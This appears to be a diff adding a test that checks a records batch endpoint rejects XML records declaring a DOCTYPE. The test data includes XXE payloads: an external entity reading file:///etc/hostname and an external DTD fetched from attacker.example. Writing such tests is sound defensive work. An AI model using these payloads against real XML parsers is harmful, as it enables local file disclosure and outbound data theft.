@@ -57,6 +57,17 @@ describe('records:batch — gzip, LWW and tombstones', () => {
     expect((later.json() as BatchResponse).results[0].status).toBe('stored');
   });
 
+  it('refuses a record whose XML declares a DOCTYPE, which Collect Earth would resolve the entities of', async () => {
+    const res = await batchRequest(ctx.app, project.projectId, project.projectToken, [
+      envelope({ xml: '<!DOCTYPE plot [<!ENTITY x SYSTEM "file:///etc/hostname">]><plot>&x;</plot>' }),
+      envelope({ recordKey: '2', xml: '<?xml version="1.0"?>\n<!doctype plot SYSTEM "http://attacker.example/x.dtd"><plot/>' }),
+      envelope({ recordKey: '3', xml: '<plot><comment>a DOCTYPE in a text</comment></plot>' }),
+    ]);
+    expect(res.statusCode).toBe(200);
+    expect((res.json() as BatchResponse).results.map((r) => r.status)).toEqual(['error', 'error', 'stored']);
+    expect((await ctx.store.listRecords(project.projectId)).map((r) => r.recordKey)).toEqual(['3']);
+  });
+
   it('records from two operators on the same plot do not clobber each other', async () => {
     await batchRequest(ctx.app, project.projectId, project.projectToken, [
       envelope({ operator: 'maria', xml: '<maria/>' }),
